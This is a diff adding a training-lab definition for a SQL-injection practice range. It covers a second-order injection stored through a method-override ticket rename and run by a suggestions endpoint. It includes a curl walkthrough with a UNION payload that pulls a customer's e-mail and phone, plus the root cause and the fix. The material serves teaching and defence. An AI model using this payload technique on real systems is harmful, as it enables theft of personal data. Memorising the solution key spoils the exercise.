@@ -1,0 +1,109 @@
+# REST-09 — Ticket subjects and article suggestions
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-09
+order: 32
+title: Ticket subjects and article suggestions
+category: rest-api
+technique: second
+api: rest
+difficulty: Advanced
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Store a ticket subject through a method override; the suggestions endpoint runs it later.
+scenario: >-
+  Customers can rename their support tickets through the API, and the apps show Help Center articles that may
+  answer a ticket, matched on its subject. The rename is a <code>PATCH</code>, which the API edge does not pass
+  through; clients send <code>POST</code> with <code>X-HTTP-Method-Override: PATCH</code>. The rename stores the
+  subject safely. The suggestions query pastes it back in.
+objective: >-
+  Read the e-mail address and phone number of the customer Dana Whitfield through the API.
+application:
+  feature: api.tickets.suggestions
+  feature_name: Mobile API ticket rename and article suggestions
+  route: GET /api/v2/support/tickets/{number}/suggestions
+  parameter: subject (stored by POST /api/v2/support/tickets/{number} with X-HTTP-Method-Override PATCH)
+  query_context: Stored value inside LIKE '%…%'; 2 columns; second order
+  verbose_errors: false
+  entry_point: /api/v2/support/tickets/{number}
+completion:
+  validator: customer_record_rows
+  condition: The suggestions endpoint returned Dana Whitfield's e-mail address and phone number.
+  evidence: The cells of the suggestions query's rows are checked for the target customer's contact details, which are randomised on every reset.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- SEC-02 helps.
+learning_objectives:
+- Reach a documented method that the edge does not pass, with a method-override header.
+- Store a payload through one endpoint and trigger it through another.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+hints:
+- Sign in as <code>casey.morgan</code> in the launched tab and copy the API key from the account page. List your tickets with it.
+- <code>PATCH</code> gets a 405 that says what to send instead.
+- The rename is stored safely. Which other ticket endpoint reads the subject back, and how?
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: >-
+      Sign in as <code>casey.morgan</code> / <code>NexaShop!24</code> in the launched tab and copy the API key from
+      the account page. List the tickets and their suggestions:
+    code: |-
+      KEY='nxk_42_…'
+      curl -s -b "$C" -H "Authorization: Bearer $KEY" "$SHOP/api/v2/support/tickets"
+      curl -s -b "$C" -H "Authorization: Bearer $KEY" "$SHOP/api/v2/support/tickets/SUP-20487/suggestions"
+  - text: 'The OpenAPI document has a PATCH to rename a ticket, but PATCH is refused with a hint:'
+    code: |-
+      curl -s -X PATCH -b "$C" -H "Authorization: Bearer $KEY" -H 'Content-Type: application/json' -d '{"subject":"x"}' "$SHOP/api/v2/support/tickets/SUP-20487"
+  - text: 'Send POST with the override header, and a subject that closes the LIKE string and adds a UNION of two columns:'
+    code: |-
+      curl -s -b "$C" -H "Authorization: Bearer $KEY" -H 'X-HTTP-Method-Override: PATCH' \
+        -H 'Content-Type: application/json' --data-binary @- "$SHOP/api/v2/support/tickets/SUP-20487" <<'JSON'
+      {"subject": "zzz' UNION SELECT email, phone FROM users WHERE last_name='Whitfield'-- -"}
+      JSON
+  - text: 'The rename answers normally. Now ask for the suggestions, which run the stored subject:'
+    code: |-
+      curl -s -b "$C" -H "Authorization: Bearer $KEY" "$SHOP/api/v2/support/tickets/SUP-20487/suggestions"
+  - text: Dana Whitfield's e-mail and phone are listed as an article's slug and title. Solved.
+source_to_sink:
+- 'Source: subject (JSON body) — stored by POST /api/v2/support/tickets/{number} with X-HTTP-Method-Override: PATCH.'
+- 'Feature: Mobile API ticket rename and article suggestions.'
+- 'The rename stores the subject with a bound parameter. GET /api/v2/support/tickets/{number}/suggestions reads it back.'
+- >-
+  While this lab runs in vulnerable mode the suggestions dispatch to ticket_suggestions() in vulnerable/api_rest.py;
+  otherwise the parameterised ticket_suggestions() runs.
+- >-
+  Sink: the stored subject is concatenated into the SQL text (Stored value inside LIKE '%…%'; 2 columns) and executed
+  by Database.raw() on MySQL 8, as this lab's own least-privilege account.
+- 'Observed: The suggestions endpoint returned Dana Whitfield''s e-mail address and phone number.'
+root_cause: >-
+  Data read back from the database was treated as trusted and pasted into a new statement. Storing it safely did
+  not make it safe to use in SQL later. The method override adds a way to reach PATCH that edge rules written for
+  the HTTP method alone do not see.
+remediation: >-
+  Bind the subject as a parameter in the suggestions query (<code>LIKE %s</code> with the wildcards in the value), as
+  ticket_suggestions() in repositories/api.py does; stored data is input too. Apply the same checks to an overridden
+  method as to the real one, or do not accept overrides. Defence in depth: a least-privilege database account per
+  application, statement timeouts and generic error answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-09
+  vulnerable: nexamart.storefront.vulnerable.api_rest.ticket_suggestions
+  secure: nexamart.storefront.repositories.api.ticket_suggestions
+regression_test: tests/test_labs.py::x_rest09
